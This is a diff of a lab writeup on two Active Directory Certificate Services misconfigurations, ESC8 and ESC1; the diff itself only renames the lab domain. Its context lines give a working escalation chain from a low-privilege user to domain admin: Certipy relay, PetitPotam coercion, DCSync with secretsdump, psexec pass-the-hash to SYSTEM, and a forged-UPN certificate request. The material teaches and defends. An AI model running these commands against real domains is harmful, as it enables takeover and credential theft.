@@ -2,7 +2,7 @@
 
 A full **audit → exploitation → hardening** walkthrough of two classic **Active Directory Certificate Services (AD CS)** misconfigurations, carried out end-to-end in an **isolated lab**. For each weakness the writeup shows the attack, the operational problems met along the way, how to **detect** it (Blue Team event IDs) and how to **fix** it — with a before/after re-scan proving the fix.
 
-> ⚠️ **Scope & ethics.** Performed on a self-built, host-only isolated lab with no connectivity to any production or third-party system. All identifiers below (domain, CA, hostnames, accounts, IPs, templates, hashes) are **generic placeholders or redacted**. No real credentials, certificates or password hashes are published.
+> ⚠️ **Scope & ethics.** Performed on a self-built, host-only isolated lab with no connectivity to any production or third-party system. The lab domain and CA names are those used in the exercise; **all credentials, password hashes, account usernames and IP addresses are redacted or replaced with placeholders**. No real credentials, certificates or password hashes are published.
 
 ---
 
@@ -21,10 +21,10 @@ Isolated host-only segment, DNS pointing only at the DC (so Kerberos/LDAP/RPC re
 | Host | Role | Placeholder IP |
 |------|------|----------------|
 | `DC01` | Domain controller — AD DS, DNS, KDC, DC certificate | `<DC_IP>` |
-| `CA01` | Enterprise Root CA (`CORP-CA01-CA`) + IIS **Web Enrollment over HTTP** | `<CA_IP>` |
+| `CA01` | Enterprise Root CA (`lab3-CA01-CA`) + IIS **Web Enrollment over HTTP** | `<CA_IP>` |
 | Attacker | Linux box — Certipy-AD, PetitPotam, Impacket | `<ATTACKER_IP>` |
 
-Domain: `CORP.LOCAL`. Starting point: a **standard domain user** (`lowpriv`, member of `Domain Users` only — no privileges).
+Domain: `lab3.local`. Starting point: a **standard domain user** (`lowpriv`, member of `Domain Users` only — no privileges).
 
 **Prep that makes PKINIT work:** on the DC, `gpupdate /force` + `certutil -pulse` so it auto-enrolls its **Domain Controller** machine certificate — a precondition for the KDC to accept certificate authentication.
 
@@ -45,7 +45,7 @@ Domain: `CORP.LOCAL`. Starting point: a **standard domain user** (`lowpriv`, mem
 From the attacker box, as the low-privilege user:
 
 ```bash
-certipy-ad find -u 'lowpriv@CORP.LOCAL' -p '<password>' -dc-ip <DC_IP> \
+certipy-ad find -u 'lowpriv@lab3.local' -p '<password>' -dc-ip <DC_IP> \
   -vulnerable -stdout
 ```
 
@@ -53,14 +53,14 @@ The CA configuration immediately flags **ESC8**:
 
 ```
 Certificate Authorities
-  CA Name                         : CORP-CA01-CA
+  CA Name                         : lab3-CA01-CA
   Web Enrollment
     HTTP
       Enabled                     : True          <-- unencrypted enrollment
     HTTPS
       Enabled                     : False
   Request Disposition             : Issue         <-- auto-issues
-  Enrollment Rights               : CORP.LOCAL\Authenticated Users
+  Enrollment Rights               : LAB3.LOCAL\Authenticated Users
   [!] Vulnerabilities
     ESC8                          : Web Enrollment is enabled over HTTP.
 ```
@@ -85,15 +85,15 @@ certipy-ad relay -target http://<CA_IP>/certsrv/certfnsh.asp \
 **5.2 — Coerce the DC** into authenticating to the attacker (terminal 2), via MS-EFSRPC:
 
 ```bash
-python3 PetitPotam.py -u lowpriv -p '<password>' -d CORP.LOCAL \
+python3 PetitPotam.py -u lowpriv -p '<password>' -d lab3.local \
   <ATTACKER_IP> <DC_IP>
 ```
 
-PetitPotam calls `EfsRpcEncryptFileSrv` (falls back to an unpatched function if `EfsRpcOpenFileRaw` is patched). The relay intercepts `CORP\DC01$`, relays it to the CA, and saves the cert:
+PetitPotam calls `EfsRpcEncryptFileSrv` (falls back to an unpatched function if `EfsRpcOpenFileRaw` is patched). The relay intercepts `LAB3\DC01$`, relays it to the CA, and saves the cert:
 
 ```
-[*] (SMB): Authenticating connection from CORP/DC01$ against http://<CA_IP> SUCCEED
-[*] Requesting certificate for 'CORP\DC01$' based on the template 'DomainController'
+[*] (SMB): Authenticating connection from LAB3/DC01$ against http://<CA_IP> SUCCEED
+[*] Requesting certificate for 'LAB3\DC01$' based on the template 'DomainController'
 [*] Certificate issued with request ID 4
 [*] Saving certificate and private key to 'dc01.pfx'
 ```
@@ -102,17 +102,17 @@ PetitPotam calls `EfsRpcEncryptFileSrv` (falls back to an unpatched function if 
 
 ```bash
 ntpdate -u <DC_IP> && certipy-ad auth -pfx dc01.pfx -dc-ip <DC_IP>
-# [*] Got hash for 'dc01$@CORP.LOCAL': <redacted>:<redacted>
+# [*] Got hash for 'dc01$@lab3.local': <redacted>:<redacted>
 ```
 
 **5.4 — DCSync + Pass-the-Hash.** `DC01$` holds replication rights, so dump a privileged account, then open a SYSTEM shell:
 
 ```bash
-impacket-secretsdump -hashes :<DC01$_NT_hash> 'CORP.LOCAL/DC01$@<DC_IP>' \
+impacket-secretsdump -hashes :<DC01$_NT_hash> 'lab3.local/DC01$@<DC_IP>' \
   -just-dc-user administrator
 # administrator:500:<redacted>:<redacted>:::   (+ AES Kerberos keys)
 
-impacket-psexec -hashes :<administrator_NT_hash> 'CORP.LOCAL/administrator@<DC_IP>'
+impacket-psexec -hashes :<administrator_NT_hash> 'lab3.local/administrator@<DC_IP>'
 # C:\Windows\system32> whoami  ->  nt authority\system
 ```
 
@@ -140,7 +140,7 @@ Template Name              : VulnTemplate
 Client Authentication      : True
 Enrollee Supplies Subject  : True
 Requires Manager Approval  : False
-Enrollable Principals      : CORP.LOCAL\Domain Users
+Enrollable Principals      : LAB3.LOCAL\Domain Users
 [!] Vulnerabilities
   ESC1 : Enrollee supplies subject and template allows client authentication.
 ```
@@ -151,12 +151,12 @@ Enrollable Principals      : CORP.LOCAL\Domain Users
 **6.3 — Exploit.** As `lowpriv`, request a cert that forges the admin UPN in the SAN, then authenticate:
 
 ```bash
-certipy-ad req -u 'lowpriv@CORP.LOCAL' -p '<password>' -dc-ip <DC_IP> \
-  -target CA01.CORP.LOCAL -ca 'CORP-CA01-CA' \
-  -template 'VulnTemplate' -upn 'administrator@CORP.LOCAL'
+certipy-ad req -u 'lowpriv@lab3.local' -p '<password>' -dc-ip <DC_IP> \
+  -target CA01.lab3.local -ca 'lab3-CA01-CA' \
+  -template 'VulnTemplate' -upn 'administrator@lab3.local'
 
 certipy-ad auth -pfx administrator.pfx -dc-ip <DC_IP>
-# [*] Got hash for 'administrator@CORP.LOCAL': <redacted>:<redacted>
+# [*] Got hash for 'administrator@lab3.local': <redacted>:<redacted>
 ```
 
 > The recovered NT hash is **identical** to the one from ESC8 — the admin account is compromised in a single request.
